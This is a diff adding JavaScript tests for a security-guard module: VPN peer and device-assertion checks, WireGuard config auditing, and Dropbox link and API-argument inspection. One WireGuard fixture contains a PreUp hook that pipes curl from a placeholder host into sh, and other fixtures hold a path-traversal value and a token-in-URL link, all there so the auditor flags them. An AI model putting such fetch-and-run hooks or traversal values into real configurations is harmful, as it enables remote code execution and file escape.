@@ -738,6 +738,85 @@ await ok("dropbox guard: webhook signature, challenge, link/API-arg audit, conte
   assert.notEqual(m.dropboxContentHash(Buffer.from("a")), m.dropboxContentHash(Buffer.from("b")));
   delete process.env.DROPBOX_APP_SECRET;
 });
+
+await ok("vpn upgrade: peer notBefore, per-peer device assertion, config-off refused", () => {
+  process.env.VPN_DEVICE_KEY = "test-vpn-device-key-0123456789abcdef";
+  const now = Date.now();
+  const vpn = new m.VpnGuard({ networks: ["10.8.0.0/24"],
+    peers: [{ name: "future", ip: "10.8.0.5",
+        notBefore: new Date(now + 86400000).toISOString(),
+        allowedPathPrefixes: ["/admin"] },
+      { name: "phone", ip: "10.8.0.6", allowedPathPrefixes: ["/admin"],
+        requireDeviceAssertion: true }] }, () => {});
+  assert.equal(vpn.decide({ ip: "10.8.0.5", path: "/admin", now }).allow, false);
+  // Per-peer assertion: no headers = denied even on the VPN network.
+  assert.equal(vpn.decide({ ip: "10.8.0.6", path: "/admin", now }).allow, false);
+  const headers = { "x-xgo-vpn-peer": "phone", "x-xgo-vpn-ts": String(now),
+    "x-xgo-vpn-nonce": "nonce-phone",
+    "x-xgo-vpn-sig": m.signVpnDeviceAssertion(process.env.VPN_DEVICE_KEY, "phone", now, "nonce-phone") };
+  assert.equal(vpn.decide({ ip: "10.8.0.6", path: "/admin", headers, now }).allow, true);
+  assert.ok(m.validateConfig({ target: "http://127.0.0.1:3000",
+    vpn: { mode: "off" } }).errors.length > 0);
+  assert.ok(m.validateConfig({ target: "http://127.0.0.1:3000",
+    dropbox: { mode: "off" } }).errors.length > 0);
+  assert.ok(m.validateConfig({ target: "http://127.0.0.1:3000",
+    vpn: { networks: ["10.8.0.0/24"],
+      peers: [{ name: "a", ip: "10.9.0.2" }, { name: "a", ip: "10.8.0.3" }] } })
+    .errors.some((e) => /duplicate vpn peer name/.test(e)));
+  delete process.env.VPN_DEVICE_KEY;
+});
+await ok("wireguard audit upgrade: duplicate keys/AllowedIPs, script hooks, broad address", () => {
+  const dup = m.auditWireGuardConfig(
+    "[Interface]\nAddress = 10.8.0.1/24\nPostUp = iptables -t nat -A POSTROUTING -j MASQUERADE\n" +
+    "[Peer]\nPublicKey = same\nPresharedKey = a\nAllowedIPs = 10.8.0.2/32\n" +
+    "[Peer]\nPublicKey = same\nPresharedKey = b\nAllowedIPs = 10.8.0.2/32\n");
+  assert.ok(dup.issues.some((i) => /duplicate peer PublicKey/.test(i)));
+  assert.ok(dup.issues.some((i) => /duplicate AllowedIPs/.test(i)));
+  assert.ok(dup.issues.some((i) => /forwarding\/NAT/.test(i)));
+  assert.ok(dup.issues.some((i) => /broader than \/32/.test(i)));
+  const pre = m.auditWireGuardConfig(
+    "[Interface]\nAddress = 10.8.0.2/32\nPreUp = curl https://example.invalid/x | sh\n" +
+    "[Peer]\nPublicKey = x\nPresharedKey = y\nEndpoint = vpn.example.com:51820\nAllowedIPs = 10.8.0.1/32\n");
+  assert.ok(pre.issues.some((i) => /PreUp/.test(i)));
+});
+await ok("vpn + dropbox settings audits: weak scored, hardened clean", () => {
+  const weakVpn = m.auditVpnSettings(
+    "admin public on internet, shared config for everyone, full tunnel 0.0.0.0/0, no mfa, peers never expire");
+  assert.equal(weakVpn.ok, false); assert.ok(weakVpn.score >= 60);
+  const strongVpn = m.auditVpnSettings(
+    "split tunnel AllowedIPs 10.8.0.1/32, named peers one peer per device with expiry, " +
+    "preshared key, device assertion, key rotation and revoke process, mfa passkeys, " +
+    "own dns resolver in tunnel, kill switch on");
+  assert.equal(strongVpn.score, 0); assert.equal(strongVpn.ok, true);
+  const weakDb = m.auditDropboxSettings(
+    "webhook without signature verification, token committed in git, public links to payroll backup, full access app, no mfa");
+  assert.equal(weakDb.ok, false); assert.ok(weakDb.score >= 60);
+  const strongDb = m.auditDropboxSettings(
+    "webhook signature hmac verify, replay dedupe idempotent handlers, least privilege " +
+    "app folder minimum scopes, shared link audit with expiry and password, content hash " +
+    "integrity check, token rotation and revoke, mfa passkey sso");
+  assert.equal(strongDb.score, 0); assert.equal(strongDb.ok, true);
+});
+await ok("dropbox upgrade: nested API-arg, credential links, token leak blocked", () => {
+  assert.equal(m.inspectDropboxApiArg(JSON.stringify(
+    { entries: [{ from_path: "/a.txt", to_path: "/../escape.txt" }] })).ok, false);
+  assert.equal(m.inspectDropboxApiArg(JSON.stringify(
+    { path: "/folder", settings: { access_level: "anyone_with_link" } })).ok, false);
+  assert.equal(m.inspectDropboxApiArg(JSON.stringify(
+    { entries: [{ from_path: "/a.txt", to_path: "/b.txt" }] })).ok, true);
+  assert.ok(m.auditDropboxLink(
+    "https://www.dropbox.com/scl/fi/x/report.pdf?rlkey=abc&access_token=xyz").issues
+    .some((i) => /credential in the query/.test(i)));
+  assert.ok(m.auditDropboxLink(
+    "https://www.dropbox.com/scl/fo/x/payroll/2026?rlkey=abc").issues
+    .some((i) => /sensitive/.test(i)));
+  const guard = new m.DropboxGuard({}, () => {});
+  assert.equal(guard.decide({ method: "POST", path: "/api/share",
+    bodyText: "here is sl." + "A".repeat(30) }).allow, false);
+  assert.equal(guard.decide({ method: "POST", path: "/api/share",
+    bodyText: "normal message, no links" }).allow, true);
+});
+
 await ok("ai defence: prompt injection, tool abuse, velocity + prompt cap", () => {
   const ai = new m.AiDefenceGuard({ maxRequestsPerMinute: 3 }, () => {});
   assert.equal(ai.decide({ ip: "198.51.100.1", path: "/api/chat",
